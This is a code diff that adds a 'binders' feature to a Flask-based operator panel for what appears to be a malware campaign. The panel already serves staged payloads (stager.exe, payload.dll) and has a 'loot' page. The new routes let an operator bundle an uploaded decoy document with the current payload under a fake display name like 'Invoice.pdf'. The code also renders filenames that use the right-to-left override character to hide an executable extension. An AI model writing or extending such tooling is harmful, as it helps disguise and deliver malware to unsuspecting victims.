@@ -20,8 +20,10 @@ import os
 import re
 import secrets
 import subprocess
+import sys
 import time
 import urllib.request
+import uuid
 from pathlib import Path
 
 from flask import (Flask, Response, abort, redirect, render_template,
@@ -32,8 +34,11 @@ CONF = ROOT / "config" / "campaign.conf"
 PAYLOAD = Path("/srv/payload")
 LOG = ROOT / "logs" / "last-rotate.log"
 ROTATE = ROOT / "tools" / "rotate.sh"
+BUILD_BINDER = ROOT / "tools" / "build_binder.sh"
+DECOYS = ROOT / "decoys"
 PATTERN = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
 FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt"}
+BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "scr"}
 
 app = Flask(__name__)
 app.secret_key = (ROOT / "panel" / "secret.key").read_bytes().strip()
@@ -284,6 +289,131 @@ def settings():
 @login_required
 def loot():
     return render_template("loot.html")
+
+
+# --- binders -----------------------------------------------------------------
+
+def current_build_id() -> str:
+    manifest_path = PAYLOAD / "manifest.txt"
+    if not manifest_path.is_file():
+        return ""
+    for line in manifest_path.read_text().splitlines():
+        if line.startswith("build="):
+            return line.partition("=")[2].strip()
+    return ""
+
+
+def rendered_form(filename: str) -> str:
+    # U+202E: everything after the marker renders right-to-left.
+    RTL = "\u202e"
+    pre, _, post = filename.partition(RTL)
+    return pre + post[::-1] if post else filename
+
+
+def binder_builds() -> list:
+    out = []
+    pattern = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
+    base = PAYLOAD
+    if not base.is_dir():
+        return out
+    for d in sorted(base.iterdir(), key=lambda p: p.stat().st_mtime, reverse=True):
+        if not pattern.fullmatch(d.name) or not d.is_dir():
+            continue
+        bdir = d / "binders"
+        if not bdir.is_dir():
+            continue
+        for f in sorted(bdir.iterdir(), key=lambda p: p.stat().st_mtime, reverse=True):
+            out.append({
+                "build": d.name,
+                "file": f.name,
+                "rendered": rendered_form(f.name),
+                "size": f.stat().st_size,
+                "mtime": f.stat().st_mtime,
+            })
+    return out
+
+
+@app.route("/binders")
+@login_required
+def binders_page():
+    return render_template("binders.html", builds=binder_builds(),
+                           build=current_build_id(),
+                           types=sorted(BINDER_TYPES))
+
+
+@app.route("/binders/build", methods=["POST"])
+@login_required
+def binders_build():
+    error = ""
+    decoy = request.files.get("decoy")
+    btype = request.form.get("type", "")
+    name = (request.form.get("name") or "").strip()
+    if not decoy or not decoy.filename:
+        error = "No decoy file uploaded."
+    elif btype not in BINDER_TYPES:
+        error = "Unknown binder type."
+    elif not name or "." not in name:
+        error = "Display name needs a fake extension, e.g. Invoice.pdf."
+    elif "/" in name or "\\" in name or "\x00" in name:
+        error = "Invalid display name."
+
+    build_id = current_build_id()
+    if not error and not build_id:
+        error = "No published build — hit rotate on the dashboard first."
+
+    result_file = ""
+    result_rendered = ""
+    log = ""
+    if not error:
+        # Decoy lands under a fresh uuid so operator uploads never collide.
+        udir = DECOYS / uuid.uuid4().hex
+        udir.mkdir(parents=True, exist_ok=True)
+        decoy_name = os.path.basename(decoy.filename)
+        decoy_path = udir / decoy_name
+        decoy.save(str(decoy_path))
+
+        proc = subprocess.run(
+            ["bash", str(BUILD_BINDER), "--type", btype,
+             "--decoy", str(decoy_path), "--name", name, "--build", build_id],
+            cwd=str(ROOT), capture_output=True, text=True, timeout=600)
+        log = (proc.stdout + proc.stderr).strip()
+        if proc.returncode != 0:
+            error = "Binder build failed — see the log below."
+
+    if not error:
+        try:
+            bdir = PAYLOAD / build_id / "binders"
+            files = [p for p in bdir.iterdir() if p.is_file()]
+            if not files:
+                error = "Binder build produced no output — see the log below."
+            else:
+                newest = max(files, key=lambda p: p.stat().st_mtime)
+                result_file = newest.name
+                result_rendered = rendered_form(newest.name)
+        except (OSError, ValueError):
+            error = "Binder build produced no output — see the log below."
+
+    return render_template("binders.html", builds=binder_builds(),
+                           build=build_id, types=sorted(BINDER_TYPES),
+                           error=error, success=not error and bool(result_file),
+                           result_file=result_file,
+                           result_rendered=result_rendered,
+                           result_build=build_id, log=log[-2000:])
+
+
+@app.route("/binders/download/<build>/<path:fname>")
+@login_required
+def binders_download(build, fname):
+    if not PATTERN.fullmatch(build) or not fname or "/" in fname or "\\" in fname:
+        abort(404)
+    path = PAYLOAD / build / "binders" / fname
+    resolved = path.resolve()
+    if not str(resolved).startswith(str((PAYLOAD / build / "binders").resolve()) + os.sep):
+        abort(404)
+    if not path.is_file():
+        abort(404)
+    return send_file(path, as_attachment=True)
+
 
 
 @app.errorhandler(404)
